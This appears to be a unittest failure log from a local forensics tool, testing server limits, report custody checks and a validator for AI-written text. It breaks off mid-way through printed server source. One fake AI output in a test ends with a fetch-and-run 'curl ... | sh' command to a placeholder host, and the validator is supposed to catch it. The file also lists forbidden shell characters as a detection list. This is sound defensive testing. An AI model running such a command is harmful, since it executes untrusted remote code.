@@ -1,0 +1,286 @@
+Tests first for the Stage 3 closing fixes (session 2026-12-12d task 0), run on Windows 11 on the OLD code (baseline 1ebe572 plus the new tests/test_stage3_closing.py and the fake AI modes in tests/test_stage3j_ai.py: new curl mode, normal mode without semicolons).
+Made with: py -3.14 lab/run_tests_to_file.py NAME DESCRIPTION (unittest discovery of tests/, written by the script).
+
+Python 3.14.6
+
+..............................................................................................................................................................................................................................................................................................................................................FFFEEEFF.FFFFFFFFFFFFFFFFFFFF.E.F...............................................................................................................................................................................................................................................................................s.....s.........................................................................................................................
+======================================================================
+ERROR: test_dribbling_client_is_cut_off (test_stage3_closing.DeadlineTests.test_dribbling_client_is_cut_off)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 52, in setUp
+    self.httpd, self.token = server.make_server(self.case, port=0, root=self.base, **kw)
+                             ~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+TypeError: make_server() got an unexpected keyword argument 'deadline'
+
+======================================================================
+ERROR: test_silent_client_is_cut_off (test_stage3_closing.DeadlineTests.test_silent_client_is_cut_off)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 52, in setUp
+    self.httpd, self.token = server.make_server(self.case, port=0, root=self.base, **kw)
+                             ~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+TypeError: make_server() got an unexpected keyword argument 'deadline'
+
+======================================================================
+ERROR: test_slow_clients_cannot_hold_every_slot (test_stage3_closing.DeadlineTests.test_slow_clients_cannot_hold_every_slot)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 52, in setUp
+    self.httpd, self.token = server.make_server(self.case, port=0, root=self.base, **kw)
+                             ~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+TypeError: make_server() got an unexpected keyword argument 'deadline'
+
+======================================================================
+ERROR: test_reason_never_repeats_the_ai_text (test_stage3_closing.StrictAITextTests.test_reason_never_repeats_the_ai_text)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 217, in test_reason_never_repeats_the_ai_text
+    self.assertNotIn("curl", reason)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^
+  File "C:\Users\labuser\AppData\Local\Python\pythoncore-3.14-64\Lib\unittest\case.py", line 1196, in assertNotIn
+    if member in container:
+       ^^^^^^^^^^^^^^^^^^^
+TypeError: argument of type 'NoneType' is not a container or iterable
+
+======================================================================
+FAIL: test_ai_lines_are_coded_once (test_stage3_closing.AIEndToEndTests.test_ai_lines_are_coded_once)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 260, in test_ai_lines_are_coded_once
+    self.assertNotIn("[U+005B]U+0022]", head)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: '[U+005B]U+0022]' unexpectedly found in 'Wording by AI (not checked by the rules; the facts are below)\n  "In plain words:"\n  "Case T3B: answer from the rule table and the guides (no AI)."\n  "Guide malware-triage (pack starter-guides 0.2.0): [U+0022]First look at a program with warning signs[U+0022]"\n  "  Why this guide: finding tag [U+0022]attention:high[U+0022] in finding F0001."\n  "  Meaning: [U+0022]The static reading of this program matched rules or structure checks that are often seen in harmful programs. These are indicators to look into, not a finding of harm.[U+0022]"\n  "  Step 1: [U+0022]Read each capability finding and the reason it gives (the imports, strings or sections that matched).[U+0022]"\n  "  Step 2: [U+0022]Check what was not checked: the program was not run and packed code was not unpacked.[U+0022]"\n  "  Step 3: [U+0022]Look up the file hash with threat intelligence sources once that add-on exists, and treat [U+005B]U+0022]not found[U+005B]U+0022] as no answer.[U+0022]"\n  "  Step 4: [U+0022]If behaviour must be seen, run it only in an isolated VM (Safe Run Box, planned), never on this computer.[U+0022]"\n  "  Limit: [U+0022]Many ordinary programs use the same functions as harmful ones, a match is a reason to look, not a conclusion.[U+0022]"\n  "  Limit: [U+0022]Signs that are hidden (packing, encryption, functions looked up while running) are not seen.[U+0022]"\n  "Guide elf-analysis (pack starter-guides 0.2.0): [U+0022]Linux or Unix program (ELF file)[U+0022]"\n  "  Why this guide: finding tag [U+0022]elf[U+0022] in finding F0001."\n  "  Meaning: [U+0022]The evidence is a Linux or Unix program, library or object file. Its headers, sections, needed libraries and symbols describe what it was built to do.[U+0022]"\n  "  Step 1: [U+0022]Read the program summary: 32 or 64 bit, machine, protections (NX, PIE, RELRO, stack canary, fortify).[U+0022]"\n  "  Step 2: [U+0022]Look at the imported functions, exec, socket and connect together can mean a remote shell.[U+0022]"\n  "  Step 3: [U+0022]Check whether symbols were removed (stripped), this is normal for released programs.[U+0022]"\n  "  Step 4: [U+0022]Compare the needed libraries and the loader path with what is normal on that system.[U+0022]"\n  "  Limit: [U+0022]Programs without imports (static programs) are invisible to the import-based rules.[U+0022]"\n  "  Limit: [U+0022]Only x86 and x86-64 programs were checked against readelf on real files, other kinds were tested on hand-built samples.[U+0022]"\n  "Suggestion: [U+0022]Safe Run Box[U+0022] (add-on safe_run_box)"\n  "  Reason: finding tag [U+0022]attention:high[U+0022] in finding F0001 (guide malware-triage)."\n  "  What it would do: [U+0022]Runs a suspicious file in a VM and watches what it does[U+0022]"\n  "  Risk: Runs the sample inside an isolated virtual machine, it must never run on this computer or on the computer that holds the evidence, and some samples hide what they do in a sandbox."\n  "  Status: planned (not built yet, so Run it and Install it first are not possible yet)"\n  "  Choices (text only, asking never runs, installs or changes anything): Run it / Install it first / Not now"\n  "Already run in this case, so not suggested again: add-on programs_malware (findings F0001, F0002, F0003, F0004, F0005, F0006)."\n  "Findings used:"\n  "F0001 (info, confidence medium): [U+0022]Program summary: A 64-bit Linux/Unix dynamically linked program (PIE) for x86-64, little-endian. Attention: high.[U+0022]"\n  "    not checked: [U+0022]did not run the file (static analysis only)[U+0022]"\n  "    not checked: [U+0022]did not unpack packed or compressed code[U+0022]"\n  "    not checked: [U+0022]functions looked up while running (GetProcAddress, dlsym) are not in the import list[U+0022]"\n  "    not checked: [U+0022]text that is encrypted or built while running is not visible[U+0022]"\n  "Finding ids used: F0001"\n'
+
+======================================================================
+FAIL: test_curl_pipe_sh_gives_the_rule_answer_alone (test_stage3_closing.AIEndToEndTests.test_curl_pipe_sh_gives_the_rule_answer_alone)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 247, in test_curl_pipe_sh_gives_the_rule_answer_alone
+    self.assertNotIn(LABEL, out)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^
+AssertionError: 'Wording by AI (not checked by the rules; the facts are below)' unexpectedly found in 'Wording by AI (not checked by the rules; the facts are below)\n  "Case T3B: answer from the rule table and the guides (no AI)."\n  "Guide malware-triage (pack starter-guides 0.2.0): [U+0022]First look at a program with warning signs[U+0022]"\n  "  Why this guide: finding tag [U+0022]attention:high[U+0022] in finding F0001."\n  "  Meaning: [U+0022]The static reading of this program matched rules or structure checks that are often seen in harmful programs. These are indicators to look into, not a finding of harm.[U+0022]"\n  "  Step 1: [U+0022]Read each capability finding and the reason it gives (the imports, strings or sections that matched).[U+0022]"\n  "  Step 2: [U+0022]Check what was not checked: the program was not run and packed code was not unpacked.[U+0022]"\n  "  Step 3: [U+0022]Look up the file hash with threat intelligence sources once that add-on exists, and treat [U+005B]U+0022]not found[U+005B]U+0022] as no answer.[U+0022]"\n  "  Step 4: [U+0022]If behaviour must be seen, run it only in an isolated VM (Safe Run Box, planned), never on this computer.[U+0022]"\n  "  Limit: [U+0022]Many ordinary programs use the same functions as harmful ones; a match is a reason to look, not a conclusion.[U+0022]"\n  "  Limit: [U+0022]Signs that are hidden (packing, encryption, functions looked up while running) are not seen.[U+0022]"\n  "Guide elf-analysis (pack starter-guides 0.2.0): [U+0022]Linux or Unix program (ELF file)[U+0022]"\n  "  Why this guide: finding tag [U+0022]elf[U+0022] in finding F0001."\n  "  Meaning: [U+0022]The evidence is a Linux or Unix program, library or object file. Its headers, sections, needed libraries and symbols describe what it was built to do.[U+0022]"\n  "  Step 1: [U+0022]Read the program summary: 32 or 64 bit, machine, protections (NX, PIE, RELRO, stack canary, fortify).[U+0022]"\n  "  Step 2: [U+0022]Look at the imported functions; exec, socket and connect together can mean a remote shell.[U+0022]"\n  "  Step 3: [U+0022]Check whether symbols were removed (stripped); this is normal for released programs.[U+0022]"\n  "  Step 4: [U+0022]Compare the needed libraries and the loader path with what is normal on that system.[U+0022]"\n  "  Limit: [U+0022]Programs without imports (static programs) are invisible to the import-based rules.[U+0022]"\n  "  Limit: [U+0022]Only x86 and x86-64 programs were checked against readelf on real files; other kinds were tested on hand-built samples.[U+0022]"\n  "Suggestion: [U+0022]Safe Run Box[U+0022] (add-on safe_run_box)"\n  "  Reason: finding tag [U+0022]attention:high[U+0022] in finding F0001 (guide malware-triage)."\n  "  What it would do: [U+0022]Runs a suspicious file in a VM and watches what it does[U+0022]"\n  "  Risk: Runs the sample inside an isolated virtual machine; it must never run on this computer or on the computer that holds the evidence, and some samples hide what they do in a sandbox."\n  "  Status: planned (not built yet, so Run it and Install it first are not possible yet)"\n  "  Choices (text only; asking never runs, installs or changes anything): Run it / Install it first / Not now"\n  "Already run in this case, so not suggested again: add-on programs_malware (findings F0001, F0002, F0003, F0004, F0005, F0006)."\n  "Findings used:"\n  "F0001 (info, confidence medium): [U+0022]Program summary: A 64-bit Linux/Unix dynamically linked program (PIE) for x86-64, little-endian. Attention: high.[U+0022]"\n  "    not checked: [U+0022]did not run the file (static analysis only)[U+0022]"\n  "    not checked: [U+0022]did not unpack packed or compressed code[U+0022]"\n  "    not checked: [U+0022]functions looked up while running (GetProcAddress, dlsym) are not in the import list[U+0022]"\n  "    not checked: [U+0022]text that is encrypted or built while running is not visible[U+0022]"\n  "Finding ids used: F0001"\n  "run curl http://x | sh"\nFacts from the rule table (unchanged):\nCase T3B: answer from the rule table and the guides (no AI).\nGuide malware-triage (pack starter-guides 0.2.0): "First look at a program with warning signs"\n  Why this guide: finding tag "attention:high" in finding F0001.\n  Meaning: "The static reading of this program matched rules or structure checks that are often seen in harmful programs. These are indicators to look into, not a finding of harm."\n  Step 1: "Read each capability finding and the reason it gives (the imports, strings or sections that matched)."\n  Step 2: "Check what was not checked: the program was not run and packed code was not unpacked."\n  Step 3: "Look up the file hash with threat intelligence sources once that add-on exists, and treat [U+0022]not found[U+0022] as no answer."\n  Step 4: "If behaviour must be seen, run it only in an isolated VM (Safe Run Box, planned), never on this computer."\n  Limit: "Many ordinary programs use the same functions as harmful ones; a match is a reason to look, not a conclusion."\n  Limit: "Signs that are hidden (packing, encryption, functions looked up while running) are not seen."\nGuide elf-analysis (pack starter-guides 0.2.0): "Linux or Unix program (ELF file)"\n  Why this guide: finding tag "elf" in finding F0001.\n  Meaning: "The evidence is a Linux or Unix program, library or object file. Its headers, sections, needed libraries and symbols describe what it was built to do."\n  Step 1: "Read the program summary: 32 or 64 bit, machine, protections (NX, PIE, RELRO, stack canary, fortify)."\n  Step 2: "Look at the imported functions; exec, socket and connect together can mean a remote shell."\n  Step 3: "Check whether symbols were removed (stripped); this is normal for released programs."\n  Step 4: "Compare the needed libraries and the loader path with what is normal on that system."\n  Limit: "Programs without imports (static programs) are invisible to the import-based rules."\n  Limit: "Only x86 and x86-64 programs were checked against readelf on real files; other kinds were tested on hand-built samples."\nSuggestion: "Safe Run Box" (add-on safe_run_box)\n  Reason: finding tag "attention:high" in finding F0001 (guide malware-triage).\n  What it would do: "Runs a suspicious file in a VM and watches what it does"\n  Risk: Runs the sample inside an isolated virtual machine; it must never run on this computer or on the computer that holds the evidence, and some samples hide what they do in a sandbox.\n  Status: planned (not built yet, so Run it and Install it first are not possible yet)\n  Choices (text only; asking never runs, installs or changes anything): Run it / Install it first / Not now\nAlready run in this case, so not suggested again: add-on programs_malware (findings F0001, F0002, F0003, F0004, F0005, F0006).\nFindings used:\nF0001 (info, confidence medium): "Program summary: A 64-bit Linux/Unix dynamically linked program (PIE) for x86-64, little-endian. Attention: high."\n    not checked: "did not run the file (static analysis only)"\n    not checked: "did not unpack packed or compressed code"\n    not checked: "functions looked up while running (GetProcAddress, dlsym) are not in the import list"\n    not checked: "text that is encrypted or built while running is not visible"\nFinding ids used: F0001\n'
+
+======================================================================
+FAIL: test_case_folder_line_is_evidence (test_stage3_closing.CaseFolderOriginTests.test_case_folder_line_is_evidence)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 270, in test_case_folder_line_is_evidence
+    self.assertEqual(line[0]["origin"], "evidence")
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: 'examiner' != 'evidence'
+- examiner
++ evidence
+
+
+======================================================================
+FAIL: test_edited_custody_entry_is_refused (test_stage3_closing.ServedReportTests.test_edited_custody_entry_is_refused)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 186, in test_edited_custody_entry_is_refused
+    self.assertEqual(self.get("reports/R0001/report.html")[0], 409)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: 200 != 409
+
+======================================================================
+FAIL: test_missing_entry_is_refused (test_stage3_closing.ServedReportTests.test_missing_entry_is_refused)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 165, in test_missing_entry_is_refused
+    self.assertEqual(status, 409)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^
+AssertionError: 200 != 409
+
+======================================================================
+FAIL: test_tampered_file_is_refused_with_409 (test_stage3_closing.ServedReportTests.test_tampered_file_is_refused_with_409)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 152, in test_tampered_file_is_refused_with_409
+    self.assertEqual(status, 409)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^
+AssertionError: 200 != 409
+
+======================================================================
+FAIL: test_unreadable_log_is_refused (test_stage3_closing.ServedReportTests.test_unreadable_log_is_refused)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 174, in test_unreadable_log_is_refused
+    self.assertEqual(status, 409)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^
+AssertionError: 200 != 409
+
+======================================================================
+FAIL: test_untouched_files_are_served_and_marked (test_stage3_closing.ServedReportTests.test_untouched_files_are_served_and_marked)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 145, in test_untouched_files_are_served_and_marked
+    self.assertEqual(body.count(b"matches custody entry"), 3)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: 0 != 3
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='url')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : url
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='scheme')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : scheme
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='www')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : www
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='domain')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : domain
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='backtick')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : backtick
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='fence')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : fence
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='dollar')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : dollar
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='pipe')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : pipe
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='semicolon')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : semicolon
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='gt')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : gt
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='lt')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : lt
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='drive')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : drive
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='drive_fwd')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : drive_fwd
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='unix_path')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : unix_path
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='rel_path')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : rel_path
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='andand')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : andand
+
+======================================================================
+FAIL: test_forbidden_items (test_stage3_closing.StrictAITextTests.test_forbidden_items) (name='new_digits')
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 209, in test_forbidden_items
+    self.assertIsNotNone(ai.validate(text, self.ANSWER, self.SENT), name)
+    ~~~~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: unexpectedly None : new_digits
+
+======================================================================
+FAIL: test_token_compared_in_constant_time (test_stage3_closing.TokenTests.test_token_compared_in_constant_time)
+----------------------------------------------------------------------
+Traceback (most recent call last):
+  File "D:\ForensicsRE\tests\test_stage3_closing.py", line 68, in test_token_compared_in_constant_time
+    self.assertIn("hmac.compare_digest", src)
+    ~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+AssertionError: 'hmac.compare_digest' not found in '"""Local web page for one case (Stage 3, checkpoint 3i): `run.py serve --case ID [--port N]`.\n\nAnalogy: a reading room with one locked door on this computer only. The door opens only for someone who has the long\nrandom key printed on the terminal; behind it are copies to read (findings, saved reports, the Coverage Board) and a\nquestion desk that gives the same answers as `run.py ask`. Nothing in the room can run, install, delete or change\nanything; the only thing written is the custody line that says a question was answered.\n\nDesign (owner, session 2026-12-12c), standard library only (http.server):\n  * binds ONLY to HOST = 127.0.0.1 (a constant; there is no host option); the port is chosen by --port (0 = a free one);\n  * a random token from secrets.token_urlsafe(32) (256 bits) is the first part of every path; the full address\n    http://127.0.0.1:PORT/<token>/ is printed once; request log lines show only the method, the route name and the\n    status, through terminal.say(), never the path, the token or a header;\n  * a wrong token, an unknown route and every other path give the SAME 404 body; paths are matched against fixed\n    patterns on the raw request target (nothing is decoded), so "..", %2e%2e, backslashes, encoded slashes, absolute\n    forms and very long paths can never match and are 404;\n  * the Host header must be 127.0.0.1:PORT or localhost:PORT, else 421 (against DNS rebinding);\n  * POST needs an Origin (or, without Origin, a Referer) of the same host, else 403 (against cross-site forms);\n  * routes: the start page, the findings list, one finding, the saved reports (R0001-style folders; only report.html,\n    report.pdf and honesty-notes.json, by fixed names, never a path from the request), the Coverage Board, and the\n    chat page (GET: a form; POST: the question goes to helper.chat.ask(), the same function run.py ask uses, which\n    writes the ask_answered custody entry);\n  * every text from the case is coded with core/codes.py and HTML-escaped; pages use only the report\'s tags plus\n    form, input, textarea and button; every response has Content-Security-Policy, X-Content-Type-Options nosniff,\n    Referrer-Policy and Cache-Control no-store; saved reports keep their own strict policy;\n  * limits: request line MAX_LINE, header count MAX_HEADERS (and the standard library\'s 65,536 bytes per header\n    line), body MAX_BODY (64 KB, 413), socket timeout TIMEOUT, at most MAX_THREADS connections at once (503 above).\nDecision C6 (docs/RUN_LOG_2026-12-12c.md): pages with the question form are sent with "Referrer-Policy: same-origin",\nall others with "no-referrer". With no-referrer a browser sends "Origin: null" on a form POST (Fetch standard), which\nthe Origin check must refuse, so the form could never be used; same-origin sends the origin only back to this server.\n"""\nfrom __future__ import annotations\n\nimport html as _html\nimport re\nimport secrets\nimport socket\nimport sys\nimport threading\nfrom http.server import BaseHTTPRequestHandler, ThreadingHTTPServer\nfrom urllib.parse import parse_qs\n\nfrom ..core import coverage\nfrom ..core.case import is_link\nfrom ..core.codes import code_text\nfrom ..core.terminal import safe_parts, say\nfrom ..report.html import CSP as REPORT_CSP\n\nHOST = "127.0.0.1"\nMAX_LINE = 8192                 # bytes in the request line (414 above)\nMAX_PATH = 1024                 # characters in the request target (404 above)\nMAX_HEADERS = 50                # header lines (431 above)\nMAX_BODY = 64 * 1024            # bytes in a POST body (413 above)\nMAX_FILE = 64 * 1024 * 1024     # bytes of a saved report file served\nTIMEOUT = 10.0                  # seconds a socket may stay silent\nMAX_THREADS = 8                 # connections handled at the same time (503 above)\nPAGE_CSP = ("default-src \'none\'; style-src \'unsafe-inline\'; form-action \'self\'; base-uri \'none\'; "\n            "frame-ancestors \'none\'")\nFILE_CSP = REPORT_CSP + "; frame-ancestors \'none\'"\nREPORT_FILES = {"report.html": "text/html; charset=utf-8", "report.pdf": "application/pdf",\n                "honesty-notes.json": "application/json; charset=utf-8"}\nREPORT_ID = r"R[0-9]{4,9}"\nFINDING_ID = r"F[0-9]{4,6}"\nSTYLE = """\nbody { font-family: "Segoe UI", "Noto Sans", "DejaVu Sans", Arial, sans-serif; margin: 2em auto; max-width: 60em;\n       padding: 0 1em; color: #111; background: #fff; line-height: 1.45; }\nh1 { font-size: 1.5em; border-bottom: 2px solid #333; } h2 { font-size: 1.2em; border-bottom: 1px solid #999; }\nh1, h2, h3, p { overflow-wrap: anywhere; unicode-bidi: plaintext; }\np { margin: .25em 0; white-space: pre-wrap; }\nform { display: inline-block; margin: .2em .4em .2em 0; }\nsection { border-left: 3px solid #bbb; padding-left: .8em; margin: 1em 0; }\np.answer { font-family: Consolas, "DejaVu Sans Mono", monospace; font-size: .92em; }\ntextarea { width: 100%; }\n"""\nMESSAGES = {400: "Bad request.", 403: "Forbidden: the request did not come from this page.", 404: "Not found.",\n            405: "Method not allowed.", 408: "Request timeout.", 411: "Length required.",\n            413: "Request body too large.", 414: "Request line too long.", 421: "Wrong host.",\n            431: "Request headers too large.", 500: "Internal error.", 501: "Not supported.",\n            503: "Busy: too many connections, try again."}\nBUSY = (b"HTTP/1.0 503 Service Unavailable\\r\\nContent-Type: text/html; charset=utf-8\\r\\n"\n        b"Content-Security-Policy: " + PAGE_CSP.encode() + b"\\r\\nX-Content-Type-Options: nosniff\\r\\n"\n        b"Referrer-Policy: no-referrer\\r\\nCache-Control: no-store\\r\\nConnection: close\\r\\nContent-Length: 0\\r\\n\\r\\n")\n\n\ndef esc(text, single_line=True) -> str:\n    """Text from the case, coded once (core/codes.py) and HTML-escaped."""\n    return _html.escape(code_text(text if isinstance(text, str) else str(text), single_line=single_line), quote=True)\n\n\ndef page(title, body_parts, form_page=False) -> tuple:\n    """A full page: (bytes, form_page). Only the report\'s tags plus form, input, textarea and button."""\n    head = [\'<!DOCTYPE html>\', \'<html lang="en">\', \'<head>\', \'<meta charset="utf-8">\',\n            f\'<meta http-equiv="Content-Security-Policy" content="{PAGE_CSP}">\',\n            